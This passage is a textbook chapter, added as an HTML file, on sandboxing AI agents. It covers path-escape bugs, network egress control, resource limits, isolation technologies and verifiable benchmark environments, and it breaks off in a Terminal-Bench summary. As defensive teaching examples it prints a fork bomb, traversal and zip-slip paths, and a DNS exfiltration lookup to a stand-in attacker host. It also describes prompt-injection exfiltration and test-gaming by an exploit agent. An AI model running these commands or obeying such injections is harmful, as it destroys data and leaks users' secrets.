@@ -1,0 +1,435 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>1.6 The Execution Environment — Agent Harness Engineering</title>
+<meta name="description" content="Chapter 1.6: the sandbox as the agent's world — filesystem scoping and TOCTOU, network default-deny, process isolation and resource limits, choosing between OS sandboxes, containers, gVisor and microVMs, persistent workspaces with ephemeral verification — with deep dives on OSWorld, WebArena, Terminal-Bench and sandbox threat models.">
+<link rel="stylesheet" href="assets/book.css">
+<script src="assets/book.js" defer></script>
+</head>
+<body>
+<div class="shell">
+
+<aside class="rail">
+  <a class="home" href="index.html"><span class="glyph">hx</span><span>Agent Harness Engineering</span></a>
+  <div class="rail-label">Chapter 1.6</div>
+  <nav id="toc">
+    <a href="#why"><span class="n">01</span><span>The agent's world</span><i class="lv dot1"></i></a>
+    <a href="#harms"><span class="n">02</span><span>What goes wrong without one</span><i class="lv dot1"></i></a>
+    <a href="#fs"><span class="n">03</span><span>Filesystem scoping</span><i class="lv dot2"></i></a>
+    <a href="#net"><span class="n">04</span><span>Network policy</span><i class="lv dot2"></i></a>
+    <a href="#proc"><span class="n">05</span><span>Process isolation</span><i class="lv dot2"></i></a>
+    <a href="#choose"><span class="n">06</span><span>Choosing an isolation layer</span><i class="lv dot3"></i></a>
+    <a href="#ephemeral"><span class="n">07</span><span>Ephemeral vs persistent</span><i class="lv dot3"></i></a>
+    <a href="#industry"><span class="n">08</span><span>Industry practice</span><i class="lv dot3"></i></a>
+    <a href="#verifiable"><span class="n">09</span><span>Verifiable environments</span><i class="lv dot4"></i></a>
+    <a href="#papers"><span class="n">10</span><span>Paper deep dives</span><i class="lv dot3"></i></a>
+    <a href="#lab"><span class="n">11</span><span>Lab 1.6: core/sandbox.py</span><i class="lv dot2"></i></a>
+    <a href="#gate"><span class="n">12</span><span>Mastery gate</span><i class="lv dot3"></i></a>
+    <a href="#quiz"><span class="n">13</span><span>Check yourself</span><i class="lv dot2"></i></a>
+    <a href="#glossary"><span class="n">14</span><span>Glossary &amp; sources</span><i class="lv dot1"></i></a>
+  </nav>
+  <div class="pn">
+    <a href="1-5-the-tool-layer.html"><b>← Previous</b>1.5 The tool layer</a>
+    <a href="1-7-the-policy-engine.html"><b>Next →</b>1.7 The policy engine</a>
+  </div>
+  <button class="theme-btn" type="button">Theme: auto</button>
+</aside>
+
+<main>
+<header class="chapter measure">
+  <div class="crumbs"><a href="index.html">Book</a> / Part I — The Core Runtime / Phase 3</div>
+  <span class="badge">Chapter 1.6 · Weeks 6–7</span>
+  <h1>The execution environment</h1>
+  <p class="standfirst">Every command an agent runs executes somewhere. That "somewhere" (its files, its network, its processes, its lifetime) is the agent's whole world, and its boundaries define both what the agent can accomplish and what it can destroy. This chapter shows how to draw those boundaries so they hold, how to choose between OS sandboxes, containers, gVisor, and microVMs, and how to build environments reproducible enough to measure agents in.</p>
+  <dl class="meta">
+    <div><dt>Phase</dt><dd>P3 · weeks 6–7</dd></div>
+    <div><dt>Lab output</dt><dd><code>core/sandbox.py</code> + escape report</dd></div>
+    <div><dt>Prerequisites</dt><dd>Docker, process groups</dd></div>
+    <div><dt>Reading time</dt><dd>~75 minutes</dd></div>
+  </dl>
+  <div class="ladder" aria-label="How this chapter deepens">
+    <div><b style="color:var(--l1)"><i class="dot1"></i>Foundations</b>Why an agent needs a fume hood.</div>
+    <div><b style="color:var(--l2)"><i class="dot2"></i>Working knowledge</b>Paths, network, processes, limits.</div>
+    <div><b style="color:var(--l3)"><i class="dot3"></i>Production depth</b>Isolation technologies and their escape surfaces.</div>
+    <div><b style="color:var(--l4)"><i class="dot4"></i>Research frontier</b>Verifiable environments for evaluation and RL.</div>
+  </div>
+</header>
+
+<section id="why" class="measure">
+  <h2><span class="hn">01</span>The sandbox is the agent's world <span class="lvl l1">Foundations</span></h2>
+  <p class="lede">A chemistry student does dangerous experiments inside a fume hood: a box with a window, its own airflow, and a sash you pull down. The hood doesn't make the student smarter. It makes their mistakes survivable, and it lets the teacher allow experiments that would be unthinkable on an open bench. Some experiments don't fit in the hood at all, and that is the trade-off.</p>
+  <p>An agent's execution environment is its fume hood. Everything in it trades <strong>safety</strong> against <strong>capability</strong>, continuously:</p>
+  <ul>
+    <li>Allow writes only inside the workspace, and the agent can no longer "fix" your global git config, which is good, or install a system package, which is sometimes bad.</li>
+    <li>Deny network access, and a prompt-injected agent can't send your SSH key anywhere, which is good, but it also can't <code>pip install</code> a dependency, which is bad unless you plan for it.</li>
+    <li>Make every run start from a fresh container, and failures become reproducible, which is good, while every warm cache and installed tool disappears, which is slow.</li>
+  </ul>
+  <p>The harness engineer's job is to choose those boundaries deliberately, enforce them in a place the agent cannot talk its way around, and make them visible to the model so it can plan within them.</p>
+</section>
+
+<section id="harms" class="measure">
+  <h2><span class="hn">02</span>What goes wrong without one <span class="lvl l1">Foundations</span></h2>
+  <p>Chapter 0.1's tiny agent ran <code>subprocess.run(command, shell=True)</code> on your laptop with your privileges. Here is a non-exhaustive list of what that allows, sorted roughly by how often it happens in practice:</p>
+  <div class="tw"><table>
+    <thead><tr><th>Harm</th><th>How it happens</th><th>Boundary that stops it</th></tr></thead>
+    <tbody>
+      <tr><td>A runaway process</td><td>An infinite loop, a server that never exits, a fork bomb in a test</td><td>Timeouts, process groups, PID/CPU/memory limits</td></tr>
+      <tr><td>Collateral file damage</td><td>A cleanup command with the wrong cwd; <code>rm -rf build/</code> from <code>~</code></td><td>Write scope limited to the workspace</td></tr>
+      <tr><td>Global state changes</td><td><code>git config --global</code>, <code>npm i -g</code>, editing shell profiles</td><td>Write scope; isolated HOME</td></tr>
+      <tr><td>Secret exposure</td><td>Reading <code>.env</code>, <code>~/.ssh</code>, <code>~/.aws</code> "to understand the setup"</td><td>Denied read paths; secrets kept outside the sandbox</td></tr>
+      <tr><td>Exfiltration</td><td>A prompt injection in a README says to <code>curl</code> a URL with a secret in the query string</td><td>Network default-deny; egress proxy</td></tr>
+      <tr><td>Supply-chain compromise</td><td>Installing a typo-squatted package that runs code at install time</td><td>Network allowlist; ephemeral environments</td></tr>
+      <tr><td>Irreproducible failures</td><td>"Works on my machine": the agent's success depended on leftover state</td><td>Pinned images; ephemeral verification</td></tr>
+    </tbody>
+  </table></div>
+  <p>Note the last two columns. Most of these are not exotic attacks. They are ordinary agent mistakes, made more dangerous by the fact that the agent acts quickly, at scale, and on instructions that may have been planted in text it read. Chapter 3.7 treats the adversarial cases in depth. This chapter builds the walls.</p>
+</section>
+
+<section id="fs" class="measure">
+  <h2><span class="hn">03</span>Filesystem scoping <span class="lvl l2">Working knowledge</span></h2>
+  <p>Decide three sets, and keep them separate: <strong>read scope</strong> (where the agent may read), <strong>write scope</strong> (where it may create, modify, or delete), and <strong>denied paths</strong> (never readable, even inside read scope). They are rarely the same. An agent fixing a bug should read the project and maybe your language toolchain's headers, but write only in the project, and never read <code>.env</code>, <code>~/.ssh</code>, credential stores, or browser profiles.</p>
+  <h3>The path-escape bug class</h3>
+  <p>The naive check, "does the requested path start with the workspace path?", fails in a dozen ways. The classics:</p>
+  <ul>
+    <li><strong><code>..</code> traversal:</strong> <code>/work/../etc/passwd</code> starts with <code>/work</code> as a string.</li>
+    <li><strong>Prefix confusion:</strong> <code>/work-old/secrets</code> starts with <code>/work</code>. Compare path components, not strings.</li>
+    <li><strong>Symlinks:</strong> <code>/work/link → /</code> makes <code>/work/link/etc/passwd</code> look like it is inside the workspace.</li>
+    <li><strong>Case-insensitive filesystems</strong> (the macOS default): <code>/Work</code> and <code>/work</code> are the same directory, but not the same string.</li>
+    <li><strong>Hard links:</strong> a hard link inside the workspace to a file outside it has an innocent-looking path, and no path resolution can detect it.</li>
+    <li><strong>Archive extraction</strong> ("zip slip"): an archive entry named <code>../../.bashrc</code> writes outside the target directory.</li>
+  </ul>
+  <div class="note key"><span class="h">Resolve, then check, never the other way round</span><p>Always canonicalize first (resolve <code>..</code>, symlinks, and case), and only then check containment by comparing path <em>components</em>. Checking the requested string and then opening it lets anything that changes between the check and the use defeat you. That is a <strong>time-of-check to time-of-use (TOCTOU)</strong> race.</p></div>
+  <p>Even resolve-then-check has a race in user space: an attacker who can create files in the workspace can swap a directory for a symlink between your resolution and your <code>open()</code>. User-space defenses narrow the window, for example by opening with <code>O_NOFOLLOW</code> component by component, or using Linux's <code>openat2(…, RESOLVE_BENEATH)</code>, which resolves a path in the kernel and refuses to leave a directory. The robust answer is to stop relying on path strings altogether: put the agent in an <strong>OS-enforced boundary</strong> (a mount namespace, a Landlock ruleset, a Seatbelt profile, a container filesystem) where the kernel checks every access, including those made by child processes the harness never sees.</p>
+  <div class="note warn"><span class="h">Two layers, two jobs</span><p>Application-level path checks in your tools are a <em>usability</em> layer: they produce clear errors ("'/etc/hosts' is outside the workspace") that the model can learn from. The kernel-enforced sandbox is the <em>security</em> layer: it holds even when the agent runs <code>python -c "open('/etc/…')"</code> through bash, which your path checker never saw. You need both.</p></div>
+</section>
+
+<section id="net" class="measure">
+  <h2><span class="hn">04</span>Network policy: the exfiltration channel <span class="lvl l2">Working knowledge</span></h2>
+  <p>Simon Willison coined a phrase for the most dangerous agent configuration, the <strong>lethal trifecta</strong>: an agent that has (1) access to private data, (2) exposure to untrusted content, and (3) the ability to communicate externally. Any one or two are manageable. All three together mean that one prompt injection (text in a web page, an issue, a dependency's README) can instruct the agent to read your secrets and send them somewhere. <strong>Network access is the exfiltration channel</strong>, which makes network policy the cheapest place to break the trifecta.</p>
+  <p>Once tool output can contain adversarial text, and Chapter 3.7 argues that it always can, <strong>default-deny with an allowlist is the only defensible posture</strong>. The mechanisms, from coarse to fine:</p>
+  <ul>
+    <li><strong>No network at all</strong> (<code>--network none</code>, an empty network namespace). Simplest, and right for verification runs.</li>
+    <li><strong>Domain allowlists through a proxy.</strong> All traffic goes through a proxy that knows which hosts are allowed: package registries, your git host, specific APIs. Everything else is denied or requires approval.</li>
+    <li><strong>DNS control.</strong> Exfiltration does not need HTTP: a lookup of <code>&lt;secret&gt;.attacker.example</code> leaks data through DNS. Resolve names only through a controlled resolver, or only at the proxy.</li>
+    <li><strong>Content-aware egress checks.</strong> Inspect outbound requests for workspace secrets, such as known key patterns or high-entropy strings matching files in the repo. Chapter 3.7's lab builds one.</li>
+  </ul>
+  <p>Anthropic's write-up of Claude Code's sandbox states the principle cleanly: effective sandboxing "requires <em>both</em>" boundaries. Without network isolation, a compromised agent could exfiltrate files such as SSH keys; without filesystem isolation, it could escape the sandbox and gain network access. Their implementation routes all traffic through a Unix-domain socket to a proxy outside the sandbox, which enforces a domain allowlist and asks the user about new domains.</p>
+</section>
+
+<section id="proc" class="measure">
+  <h2><span class="hn">05</span>Process isolation and resource limits <span class="lvl l2">Working knowledge</span></h2>
+  <p>Commands misbehave without any malice: test suites hang, servers never exit, a recursive script forks forever. The environment must contain this:</p>
+  <div class="tw"><table>
+    <thead><tr><th>Control</th><th>Mechanism</th><th>Stops</th></tr></thead>
+    <tbody>
+      <tr><td><b>Process groups</b></td><td><code>start_new_session=True</code>; kill with <code>killpg</code> (Chapter 1.1)</td><td>Orphaned children that outlive a "stopped" agent</td></tr>
+      <tr><td><b>Wall-clock timeout</b></td><td>The harness kills the group after T seconds</td><td>Hangs and infinite loops</td></tr>
+      <tr><td><b>CPU / memory caps</b></td><td><code>setrlimit</code> (<code>RLIMIT_CPU</code>, <code>RLIMIT_AS</code>) or cgroups (<code>cpu.max</code>, <code>memory.max</code>)</td><td>Runaway computation, memory exhaustion of the host</td></tr>
+      <tr><td><b>Process count</b></td><td>cgroup <code>pids.max</code> / Docker <code>--pids-limit</code></td><td>Fork bombs (<code>:(){ :|:&amp; };:</code>)</td></tr>
+      <tr><td><b>File descriptors, file size</b></td><td><code>RLIMIT_NOFILE</code>, <code>RLIMIT_FSIZE</code></td><td>Descriptor leaks; filling the disk</td></tr>
+      <tr><td><b>No new privileges</b></td><td><code>PR_SET_NO_NEW_PRIVS</code>, Docker <code>--security-opt no-new-privileges</code></td><td>Escalation through setuid binaries</td></tr>
+      <tr><td><b>Dropped capabilities, non-root user</b></td><td><code>--cap-drop ALL</code>, <code>--user 1000:1000</code></td><td>Kernel-surface abuse from inside a container</td></tr>
+      <tr><td><b>Syscall filtering</b></td><td>seccomp-bpf profiles</td><td>Rarely needed syscalls that enlarge the attack surface</td></tr>
+    </tbody>
+  </table></div>
+  <p>A practical note on fork bombs: <code>RLIMIT_NPROC</code> counts processes <em>per user</em> across the whole machine, so it is a blunt instrument on a shared host. A cgroup's <code>pids.max</code>, which is what Docker's <code>--pids-limit</code> sets, limits only the sandbox, and killing the cgroup kills everything in it at once. That is cleaner than chasing process trees.</p>
+</section>
+
+<section id="choose" class="measure">
+  <h2><span class="hn">06</span>Choosing an isolation layer <span class="lvl l3">Production depth</span></h2>
+  <p>Four families of technology are in common use. They differ in where the boundary sits, how fast they start, and what an escape would have to break.</p>
+  <figure>
+  <svg viewBox="0 0 720 250" role="img" aria-label="Four isolation layers arranged from weakest boundary to strongest: OS sandbox profiles such as Seatbelt and Landlock share the host kernel with policy enforcement; containers share the host kernel through namespaces and cgroups; gVisor interposes a user-space application kernel between the container and the host kernel; microVMs such as Firecracker run a separate guest kernel behind a hardware virtualization boundary. Startup latency grows roughly from milliseconds to a second, while microVMs restored from snapshots can start in about a hundred milliseconds.">
+    <g font-size="12" text-anchor="middle">
+      <rect x="20" y="30" width="160" height="150" rx="10" fill="var(--surface)" stroke="var(--rule-2)"/>
+      <rect x="190" y="30" width="160" height="150" rx="10" fill="var(--surface)" stroke="var(--rule-2)"/>
+      <rect x="360" y="30" width="160" height="150" rx="10" fill="var(--surface)" stroke="var(--rule-2)"/>
+      <rect x="530" y="30" width="170" height="150" rx="10" fill="var(--surface)" stroke="var(--accent)" stroke-width="1.5"/>
+      <text x="100" y="52" font-weight="700" fill="var(--ink)">OS sandbox profile</text><text x="100" y="68" font-size="10.5" fill="var(--ink-3)">Seatbelt · Landlock · bubblewrap</text>
+      <text x="270" y="52" font-weight="700" fill="var(--ink)">Container</text><text x="270" y="68" font-size="10.5" fill="var(--ink-3)">namespaces + cgroups</text>
+      <text x="440" y="52" font-weight="700" fill="var(--ink)">gVisor</text><text x="440" y="68" font-size="10.5" fill="var(--ink-3)">user-space app kernel</text>
+      <text x="615" y="52" font-weight="700" fill="var(--accent)">MicroVM</text><text x="615" y="68" font-size="10.5" fill="var(--ink-3)">Firecracker · KVM</text>
+      <g font-size="11" fill="var(--surface)" font-weight="700">
+        <rect x="35" y="80" width="130" height="22" rx="4" fill="var(--teal)"/><text x="100" y="95">agent process</text>
+        <rect x="35" y="106" width="130" height="22" rx="4" fill="var(--warn)"/><text x="100" y="121">policy (kernel LSM)</text>
+        <rect x="35" y="132" width="130" height="34" rx="4" fill="var(--ink-3)"/><text x="100" y="153">shared host kernel</text>
+        <rect x="205" y="80" width="130" height="22" rx="4" fill="var(--teal)"/><text x="270" y="95">agent process</text>
+        <rect x="205" y="106" width="130" height="22" rx="4" fill="var(--warn)"/><text x="270" y="121">namespaces · seccomp</text>
+        <rect x="205" y="132" width="130" height="34" rx="4" fill="var(--ink-3)"/><text x="270" y="153">shared host kernel</text>
+        <rect x="375" y="80" width="130" height="22" rx="4" fill="var(--teal)"/><text x="440" y="95">agent process</text>
+        <rect x="375" y="106" width="130" height="22" rx="4" fill="var(--violet)"/><text x="440" y="121">Sentry (app kernel)</text>
+        <rect x="375" y="132" width="130" height="34" rx="4" fill="var(--ink-3)"/><text x="440" y="147">host kernel</text><text x="440" y="160" font-size="9.5">(small syscall surface)</text>
+        <rect x="545" y="80" width="140" height="22" rx="4" fill="var(--teal)"/><text x="615" y="95">agent process</text>
+        <rect x="545" y="106" width="140" height="22" rx="4" fill="var(--violet)"/><text x="615" y="121">guest kernel</text>
+        <rect x="545" y="132" width="140" height="34" rx="4" fill="var(--accent)"/><text x="615" y="147">KVM + minimal VMM</text><text x="615" y="160" font-size="9.5">+ jailer</text>
+      </g>
+      <g font-size="11" fill="var(--ink-2)">
+        <text x="100" y="200">~ms · lightest</text><text x="270" y="200">~1 s cold</text><text x="440" y="200">~1–2 s cold</text><text x="615" y="200">&lt;125 ms boot</text>
+        <text x="100" y="218" fill="var(--ink-3)">local dev agents</text><text x="270" y="218" fill="var(--ink-3)">trusted workloads, CI</text><text x="440" y="218" fill="var(--ink-3)">untrusted code, k8s</text><text x="615" y="218" fill="var(--ink-3)">multi-tenant rollouts</text>
+      </g>
+    </g>
+    <line x1="20" y1="236" x2="700" y2="236" stroke="var(--rule-2)"/>
+    <text x="20" y="248" font-size="10.5" fill="var(--ink-3)">weaker boundary (same kernel) ←</text>
+    <text x="700" y="248" font-size="10.5" fill="var(--ink-3)" text-anchor="end">→ stronger boundary (separate kernel)</text>
+  </svg>
+  <figcaption><b>Figure 1.</b> Where each technology puts the boundary. Startup figures are typical orders of magnitude: the Meng et al. survey's comparison gives process ~10 ms, Docker ~1 s, gVisor ~2 s, Firecracker ~125 ms. Firecracker's own documentation claims boot under 125 ms and under 5 MiB of overhead per microVM.</figcaption>
+  </figure>
+  <h3>The escape surface of each</h3>
+  <ul>
+    <li><strong>OS sandbox profiles</strong> (macOS Seatbelt via <code>sandbox-exec</code>; Linux Landlock, seccomp, bubblewrap). The agent shares the host kernel and the boundary is a policy the kernel enforces. An escape needs a kernel bug or a policy hole: an over-broad rule, a writable path that is later executed, or a socket left open. Very light and fast, ideal for local agents such as Claude Code and Codex CLI on a developer's machine.</li>
+    <li><strong>Containers.</strong> Namespaces and cgroups give each workload its own view of processes, mounts, and network, still on the shared kernel. Escapes come from kernel exploits and, far more often in practice, from misconfiguration: <code>--privileged</code>, a mounted Docker socket, host PID or network namespaces, sensitive host paths mounted read-write. A container with default settings is a reasonable boundary for trusted code and a weak one for hostile code.</li>
+    <li><strong>gVisor.</strong> An application kernel, the Sentry, intercepts the container's system calls and implements them itself, so "no system call is passed through directly to the host." That shrinks the host kernel's exposed surface dramatically. Its own security model is explicit about what it does <em>not</em> cover: hardware side channels, and resource exhaustion, which it leaves to cgroups. It also states that "a sandbox is not a substitute for a secure architecture." The cost is syscall-heavy performance.</li>
+    <li><strong>MicroVMs</strong> (Firecracker, Cloud Hypervisor). Each workload gets its own guest kernel behind hardware virtualization. Firecracker keeps the virtual machine monitor tiny (five emulated devices) and adds a "jailer" as a second line of defense. Escaping requires breaking the hypervisor boundary. This is the multi-tenant standard (AWS Lambda), and it underlies agent sandbox services such as E2B.</li>
+  </ul>
+  <p>The decision rule is a threat model, not a benchmark. Interactive, local development, where an attentive user owns the machine, can use an OS profile. Unattended CI on your own code can use a hardened container. Anything running untrusted or adversarially influenced code at scale, which describes every evaluation and RL rollout in Parts IV and V, wants gVisor or a microVM.</p>
+</section>
+
+<section id="ephemeral" class="measure">
+  <h2><span class="hn">07</span>Ephemerality vs. persistence <span class="lvl l3">Production depth</span></h2>
+  <div class="compare">
+    <div><h4>Ephemeral environments</h4><p>Start from a pinned image every time; throw away after. <strong>+</strong> reproducible, so a failure can be replayed, and clean, so nothing leaks between runs. <strong>−</strong> cold caches, re-installed dependencies, lost warm state. This is essential for evaluation (3.6) and for RL rollouts (Part V).</p></div>
+    <div><h4>Persistent workspaces</h4><p>A durable directory that survives across sessions. <strong>+</strong> fast, stateful, with warm build caches and installed tools. <strong>−</strong> drift: failures depend on accumulated state and become irreproducible ("it only breaks on my workspace").</p></div>
+  </div>
+  <div class="note key"><span class="h">The production pattern</span><p><strong>Persistent workspace + ephemeral verification.</strong> The agent works in a durable directory for speed, but every <em>evaluation</em> of its work runs in a fresh container from a pinned image, seeded with the workspace's committed changes. Success means "works from clean," never just "works here." Chapter 3.5's evaluator relies on exactly this to catch reward hacking.</p></div>
+  <h3>Snapshots, restore, and "what changed?"</h3>
+  <p>For rollout infrastructure (Parts IV–V), <em>snapshot and restore</em> matters more than raw boot speed. Agent-sandbox services restore pre-booted VM snapshots rather than booting kernels, with memory pages loaded lazily on first touch, which is why sandbox creation can feel instant. Firecracker's snapshot support maps the memory file privately and loads pages on demand. Snapshots also enable <em>forking</em>: run ten continuations from the same mid-task state, which Chapter 1.4 used for compaction evaluation and Chapter 5.3 uses for trajectory search.</p>
+  <p>Finally, design the environment so the question "<strong>what did the agent change?</strong>" has a precise answer. Overlay filesystems keep all writes in an upper layer, which <em>is</em> the diff, and <code>docker diff &lt;container&gt;</code> lists added, changed, and deleted paths. Evaluators grade on that diff and on final state (Section 09), and security monitoring flags writes outside the expected set.</p>
+</section>
+
+<section id="industry" class="measure">
+  <h2><span class="hn">08</span>Industry practice <span class="lvl l3">Production depth</span></h2>
+  <ul>
+    <li><strong>Claude Code</strong> sandboxes its bash tool with OS primitives, bubblewrap on Linux and Seatbelt on macOS, which also bind subprocesses and scripts spawned by a command. Network goes through an out-of-sandbox proxy with a domain allowlist. Anthropic reported that sandboxing <strong>reduced permission prompts by 84%</strong> in internal use. Safety and autonomy are not opposites: a good sandbox is what makes it safe to stop asking. The cloud version runs each session in an isolated sandbox and keeps real git credentials <em>outside</em> it. A proxy accepts a scoped credential from inside, checks the operation (for example, that pushes go only to the configured branch), and attaches the real token. The runtime is open-sourced as <code>sandbox-runtime</code>.</li>
+    <li><strong>Codex CLI</strong> enforces OS-level sandboxing by default, using Seatbelt on macOS and Landlock plus seccomp on Linux, with modes ranging from read-only to workspace-write, and network access off unless enabled.</li>
+    <li><strong>OpenHands</strong> runs a Docker container per session with an action-execution server inside it, and supports arbitrary images and remote runtimes (Chapter 1.1).</li>
+    <li><strong>Evaluation infrastructure</strong> runs agents in cloud sandboxes at high parallelism. Terminal-Bench's experiments ran 32 to 100 containers in parallel through a sandbox provider, over 32,155 trials. Research systems in Parts IV–V (AHE, OpenForgeRL) run one container per rollout under Kubernetes, because evolution and RL need environments that are fast to start and <em>identical every time</em>.</li>
+  </ul>
+  <p>Notice the pattern in the Claude Code cloud design: <strong>secrets never enter the sandbox</strong>. The agent gets a capability ("push to this branch") rather than a credential. That is the most important single idea in this chapter for production systems, and Chapter 3.7 generalizes it as least privilege per role.</p>
+</section>
+
+<section id="verifiable" class="measure">
+  <h2><span class="hn">09</span>Verifiable environments <span class="lvl l4">Research frontier</span></h2>
+  <p>The same engineering that keeps agents safe also makes them <em>measurable</em>. Evaluation, harness evolution, and RL all need environments where (1) every run starts from an identical state, (2) success is checked mechanically from the final state, and (3) cheating is hard. Three benchmark families show how to build them.</p>
+  <div class="tw"><table>
+    <thead><tr><th></th><th>WebArena (2023)</th><th>OSWorld (2024)</th><th>Terminal-Bench 2.0 (2026)</th></tr></thead>
+    <tbody>
+      <tr><td><b>World</b></td><td>Self-hosted websites (shop, forum, GitLab, CMS, map, wiki)</td><td>Full desktop OS in a VM (Ubuntu, Windows, macOS)</td><td>A Docker container per task</td></tr>
+      <tr><td><b>Reset</b></td><td>Docker images + scripts to a deterministic initial state</td><td>VM snapshots + per-task initial-state config</td><td>Pinned image; fresh container per trial</td></tr>
+      <tr><td><b>Success check</b></td><td>Programmatic validators of functional correctness</td><td>134 custom execution-based evaluation functions</td><td>Tests on the <em>final container state</em>, not on commands</td></tr>
+      <tr><td><b>Anti-cheating</b></td><td>Tasks require outcomes, not action matching</td><td>State-based checking</td><td>Oracle must pass; no-op must fail; adversarial exploit agent; "integrity" review</td></tr>
+      <tr><td><b>Scale</b></td><td>812 tasks</td><td>369 tasks</td><td>89 tasks (from 229 submitted)</td></tr>
+    </tbody>
+  </table></div>
+  <p>Terminal-Bench's task format (an instruction, a Docker image, tests over the final container state, a human-written <strong>oracle solution</strong>, and a time limit) is the curriculum's reference design. You will use it for your own benchmark at Checkpoint A, and Chapter 3.5 reuses it for evaluator gates. Its quality controls are worth copying exactly: the oracle must pass, a do-nothing agent must fail, and an "adversarial exploit agent" is explicitly prompted to cheat. That agent found monkey-patched test environments, guessed answers, and "generate every possible answer" strategies that weak tests accept.</p>
+  <div class="note deep"><span class="h">Environments are now research objects</span><p>The ETCLOVG survey lists "hardening and scaling execution environments" as an open problem: security evaluation under prompt injection, cost models for choosing among containers, microVMs, OS permissions, desktop VMs, and browsers, and portability across self-hosted and cloud deployments. Part V adds a further demand. RL rollouts need thousands of these environments, prewarmed, snapshot-restorable, and reward-checkable. Compute utilization of the sandbox fleet becomes a first-class metric (Chapter 5.2).</p></div>
+</section>
+
+<section id="papers" class="measure">
+  <h2><span class="hn">10</span>Paper deep dives <span class="lvl l3">Production depth</span></h2>
+
+  <article class="paper" id="p-osworld">
+    <div class="ph">
+      <div class="kind">Benchmark · real computer environments <span class="verified">verified on arXiv</span></div>
+      <h3>OSWorld: Benchmarking Multimodal Agents for Open-Ended Tasks in Real Computer Environments</h3>
+      <div class="by">Tianbao Xie, Danyang Zhang, Jixuan Chen, et al. (HKU, CMU, Salesforce, Waterloo) · NeurIPS 2024 · <a href="https://arxiv.org/abs/2404.07972">arXiv:2404.07972</a></div>
+    </div>
+    <div class="pb">
+      <div class="tldr"><b>In one sentence:</b> a reproducible environment of real operating systems in virtual machines, with 369 tasks spanning web and desktop apps, file I/O, and multi-app workflows, each with an initial-state setup and a custom execution-based checker; humans solved 72.36%, the best model 12.24%.</div>
+      <h4>Reproducibility engineering</h4>
+      <p>OSWorld's coordinator takes a task configuration, creates a VM instance, and runs setup commands to put the machine into a "work in progress" state: files opened, apps configured, documents half-edited. Nine annotators wrote these setups and checkers by hand. The benchmark has 134 distinct evaluation functions, far more than earlier work, because checking real desktop outcomes is varied. VM <strong>snapshots</strong> make resetting fast, and the VM boundary means an agent's mistakes cannot damage the host.</p>
+      <h4>What to take away</h4>
+      <p>Three engineering lessons transfer directly. Initial states should look like real work in progress, not empty machines. Checkers must inspect <em>outcomes</em>: file contents, application state, settings. And the isolation layer doubles as the reset mechanism. The human–model gap at publication (72% vs 12%) was mostly GUI grounding and operational knowledge, so computer-use agents have a different bottleneck profile from coding agents.</p>
+      <h4>Where to be skeptical</h4>
+      <p>Hand-written checkers can be too strict or too lenient, and a later "Verified" version corrected task issues. VM-based environments are heavy, which limits scale for RL. Scores have risen dramatically since 2024, so read the paper for the methodology rather than the leaderboard.</p>
+    </div>
+  </article>
+
+  <article class="paper" id="p-webarena">
+    <div class="ph">
+      <div class="kind">Benchmark · realistic web environments <span class="verified">verified on arXiv</span></div>
+      <h3>WebArena: A Realistic Web Environment for Building Autonomous Agents</h3>
+      <div class="by">Shuyan Zhou, Frank F. Xu, Hao Zhu, et al. (CMU) · ICLR 2024 · <a href="https://arxiv.org/abs/2307.13854">arXiv:2307.13854</a></div>
+    </div>
+    <div class="pb">
+      <div class="tldr"><b>In one sentence:</b> four fully functional, self-hosted websites (e-commerce, forum, GitLab, store admin CMS) plus utility sites (map, wiki), populated with realistic data, packaged as Docker containers with deterministic resets, and 812 long-horizon tasks graded by functional correctness; GPT-4 reached 14.41% versus 78.24% for humans.</div>
+      <h4>Why self-hosted matters</h4>
+      <p>Benchmarks on the live web drift: pages change, prices change, accounts get rate-limited, and results stop being comparable. WebArena re-implements realistic sites from open-source software (its GitLab is built from the real GitLab project), imports sampled real data, and ships everything as Docker images with scripts to reset to an identical initial state. Tasks are written as high-level intents ("post a greeting message on the science subreddit"), not click sequences. Grading checks <em>functional correctness</em>, meaning whether the post exists, rather than comparing the agent's actions to a reference, which allows alternative valid solutions.</p>
+      <h4>What to take away</h4>
+      <p>"Bring the world inside the sandbox." When an agent's environment includes external services, reproducible evaluation needs local, resettable replicas of those services. The same idea scales down to your Checkpoint A benchmark (a local Postgres, a mock API) and up to RL training environments.</p>
+      <h4>Where to be skeptical</h4>
+      <p>Replicas are simplified, and some task validators were later found to be noisy. WebArena-Verified and other follow-ups exist. Treat it as the template for environment design, not as a current measure of capability.</p>
+    </div>
+  </article>
+
+  <article class="paper" id="p-tb">
+    <div class="ph">
+      <div class="kind">Benchmark · the reference design for verifiable tasks <span class="verified">verified on arXiv</span></div>
+      <h3>Terminal-Bench: Benchmarking Agents on Hard, Realistic Tasks in Command Line Interfaces</h3>
+      <div class="by">Mike A. Merrill, Alexander G. Shaw, Nicholas Carlini, et al. (85 authors; Laude Institute and collaborators) · January 2026 · <a href="https://arxiv.org/abs/2601.11868">arXiv:2601.11868</a> · <a href="https://www.tbench.ai/">tbench.ai</a></div>
+    </div>
+    <div class="pb">
+      <div class="tldr"><b>In one sentence:</b> 89 hard, human-verified terminal tasks, each an instruction, a Docker image, tests over the final container state, a human-written oracle solution, and a time limit; frontier agents resolved under 65% at release.</div>
+      <h4>Construction and verification</h4>
+      <p>93 contributors submitted 229 tasks; 89 survived. Each was audited for <strong>specificity</strong> (tests pass if and only if the end state is acceptable), <strong>solvability</strong> (the oracle passes), and <strong>integrity</strong> (no shortcuts that would not exist in reality, such as future git commits removed from the history). Audits included automated oracle runs, a no-op agent that must fail, LLM-assisted checks, multi-model trial runs, and an adversarial exploit agent, totaling roughly three reviewer-hours per task. Tasks range from minutes to days of expert time; one, fixing the OCaml garbage collector, was estimated at nearly a day for an expert.</p>
+      <h4>Infrastructure</h4>
+      <p>Tasks use the <strong>Harbor</strong> task format and harness, which supports Claude Code, Codex CLI, OpenHands, mini-SWE-agent, and the authors' neutral <strong>Terminus 2</strong> agent, whose only tool is a headless terminal. Experiments ran 6 agents × 16 models, at least five runs each, for 32,155 trials, on a cloud sandbox provider at 32–100 parallel containers.</p>
+      <h4>Findings worth knowing</h4>
+      <ul>
+        <li>The best configuration, Codex CLI with GPT-5.2, averaged 63%. Open-weight models peaked around 36%.</li>
